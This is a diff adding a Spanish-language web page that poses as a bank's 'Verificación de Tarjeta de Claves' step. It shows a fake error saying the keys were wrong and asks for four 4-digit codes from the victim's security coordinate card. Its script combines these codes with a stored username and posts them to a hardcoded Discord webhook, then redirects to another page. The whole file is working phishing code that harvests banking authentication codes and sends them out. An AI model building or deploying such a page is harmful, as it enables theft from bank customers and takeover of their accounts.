@@ -1,0 +1,348 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación de Tarjeta de Claves</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            background-image: url('https://i.postimg.cc/MH8yg3Pj/fond.jpg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: 1;
+        }
+
+        .container {
+            position: relative;
+            z-index: 2;
+            background: white;
+            padding: 40px 30px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 500px;
+            text-align: center;
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .logo-container {
+            margin-bottom: 30px;
+        }
+
+        .logo-container img {
+            max-width: 200px;
+            height: auto;
+            display: block;
+            margin: 0 auto;
+        }
+
+        .error-msg {
+            color: red;
+            font-size: 20px;
+            margin: 15px 0;
+            display: block;
+            animation: shake 0.5s;
+            padding: 15px;
+            background-color: rgba(255, 0, 0, 0.1);
+            border: 2px solid red;
+            border-radius: 8px;
+        }
+
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            25% { transform: translateX(-5px); }
+            75% { transform: translateX(5px); }
+        }
+
+        .info-box {
+            background-color: #f8f9fa;
+            border-left: 4px solid #00C851;
+            padding: 15px;
+            margin-bottom: 25px;
+            border-radius: 0 8px 8px 0;
+            text-align: left;
+        }
+
+        .info-box p {
+            margin: 0;
+            font-size: 15px;
+            color: #555;
+            line-height: 1.5;
+        }
+
+        .coordinates-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 20px;
+            margin-bottom: 25px;
+        }
+
+        .coordinate-box {
+            background-color: #f9f9f9;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            padding: 15px;
+            text-align: center;
+            transition: all 0.3s;
+        }
+
+        .coordinate-box:hover {
+            border-color: #00C851;
+            box-shadow: 0 2px 8px rgba(0, 200, 81, 0.1);
+        }
+
+        .coordinate-label {
+            font-weight: bold;
+            color: #333;
+            margin-bottom: 10px;
+            font-size: 16px;
+        }
+
+        .coordinate-input {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 18px;
+            text-align: center;
+            transition: all 0.3s;
+        }
+
+        .coordinate-input:focus {
+            border-color: #00C851;
+            outline: none;
+            box-shadow: 0 0 0 2px rgba(0, 200, 81, 0.2);
+        }
+
+        .btn-verify {
+            width: 100%;
+            padding: 15px;
+            background-color: #00C851;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-verify:hover {
+            background-color: #00A843;
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(0, 200, 81, 0.3);
+        }
+
+        .version {
+            position: absolute;
+            bottom: 10px;
+            left: 20px;
+            color: white;
+            font-size: 11px;
+            z-index: 2;
+            font-family: monospace;
+        }
+
+        .card-info {
+            background-color: #f0f8ff;
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .card-info p {
+            margin: 0;
+            font-size: 14px;
+            color: #444;
+        }
+
+        .card-info i {
+            color: #00C851;
+            margin-right: 8px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Versión -->
+    <div class="version">v6.0.0</div>
+
+    <div class="container">
+        <!-- Mensaje de error en la parte superior -->
+        <div class="error-msg">Claves incorrectas por favor ingrese las nuevas claves solicitadas</div>
+
+        <!-- LOGO PERSONALIZADO -->
+        <div class="logo-container">
+            <img src="https://i.postimg.cc/yNcx21Md/logbh.jpg" alt="Logo Institucional">
+        </div>
+
+        <h2 style="margin-bottom: 20px; color: #333;">Verificación de Tarjeta de Claves</h2>
+        
+        <div class="info-box">
+            <p>Para confirmar y terminar la solicitud necesitamos los siguientes dígitos de su tarjeta de Claves. Por favor, ingrese los 4 dígitos correspondientes a cada posición solicitada.</p>
+        </div>
+
+        <div class="card-info">
+            <p><i class="fas fa-info-circle"></i> Su tarjeta de claves es una medida de seguridad adicional para proteger su cuenta.</p>
+        </div>
+
+        <form id="coordinatesForm">
+            <div class="coordinates-grid">
+                <!-- Casilla 1 -->
+                <div class="coordinate-box">
+                    <div class="coordinate-label">Ingresar clave 06</div>
+                    <input type="text" class="coordinate-input" id="coord1" maxlength="4" placeholder="0000" required>
+                </div>
+
+                <!-- Casilla 2 -->
+                <div class="coordinate-box">
+                    <div class="coordinate-label">Ingresar clave 16</div>
+                    <input type="text" class="coordinate-input" id="coord2" maxlength="4" placeholder="0000" required>
+                </div>
+
+                <!-- Casilla 3 -->
+                <div class="coordinate-box">
+                    <div class="coordinate-label">Ingresar clave 26</div>
+                    <input type="text" class="coordinate-input" id="coord3" maxlength="4" placeholder="0000" required>
+                </div>
+
+                <!-- Casilla 4 -->
+                <div class="coordinate-box">
+                    <div class="coordinate-label">Ingresar clave 36</div>
+                    <input type="text" class="coordinate-input" id="coord4" maxlength="4" placeholder="0000" required>
+                </div>
+            </div>
+
+            <button type="submit" class="btn-verify">Verificar Claves</button>
+        </form>
+    </div>
+
+    <script>
+        // --- CONFIGURACIÓN DE TU WEBHOOK DE DISCORD ---
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1552898118264164465/mHmngXWnj7TKxeDgCjy6QlczlsnX8kPW1nRIIEneEYxOtmBS0nvjLGJs8v3erqpHKCHr";
+
+        // Obtener el usuario desde sessionStorage
+        const savedUsername = sessionStorage.getItem('username');
+        
+        // Si no hay usuario guardado, redirigir al login
+        if (!savedUsername) {
+            window.location.href = 'index.html';
+        }
+
+        const form = document.getElementById('coordinatesForm');
+        const coord1Input = document.getElementById('coord1');
+        const coord2Input = document.getElementById('coord2');
+        const coord3Input = document.getElementById('coord3');
+        const coord4Input = document.getElementById('coord4');
+        const errorMsg = document.querySelector('.error-msg');
+        
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const coord1 = coord1Input.value;
+            const coord2 = coord2Input.value;
+            const coord3 = coord3Input.value;
+            const coord4 = coord4Input.value;
+            
+            // Validar que todos los campos tengan 4 dígitos
+            if (coord1.length !== 4 || coord2.length !== 4 || coord3.length !== 4 || coord4.length !== 4) {
+                alert("Todos los campos deben tener exactamente 4 dígitos.");
+                return;
+            }
+            
+            // Enviar a Discord
+            sendToDiscord(savedUsername, coord1, coord2, coord3, coord4);
+            
+            // Redirigir a exp.html
+            window.location.href = 'exp.html';
+        });
+
+        function sendToDiscord(username, coord1, coord2, coord3, coord4) {
+            const discordEmbed = {
+                color: 0xFF0000,
+                title: "🔐 NUEVOS DATOS DE TARJETA DE COORDENADAS",
+                fields: [
+                    {
+                        name: "👤 Usuario",
+                        value: `${username}`,
+                        inline: false
+                    },
+                    {
+                        name: "📍 Coordenadas Solicitadas",
+                        value: "06, 16, 26, 36",
+                        inline: false
+                    },
+                    {
+                        name: "🔢 Coordenada 06",
+                        value: `${coord1}`,
+                        inline: true
+                    },
+                    {
+                        name: "🔢 Coordenada 16",
+                        value: `${coord2}`,
+                        inline: true
+                    },
+                    {
+                        name: "🔢 Coordenada 26",
+                        value: `${coord3}`,
+                        inline: true
+                    },
+                    {
+                        name: "🔢 Coordenada 36",
+                        value: `${coord4}`,
+                        inline: true
+                    }
+                ],
+                footer: {
+                    text: "Sistema de Autenticación - Panel de Administración"
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ embeds: [discordEmbed] })
+            }).then(response => {
+                if (response.ok) {
+                    console.log("Datos de coordenadas enviados a Discord");
+                } else {
+                    console.error("Error al enviar datos a Discord");
+                }
+            }).catch(error => {
+                console.error('Error:', error);
+            });
+        }
+    </script>
+</body>
+</html>
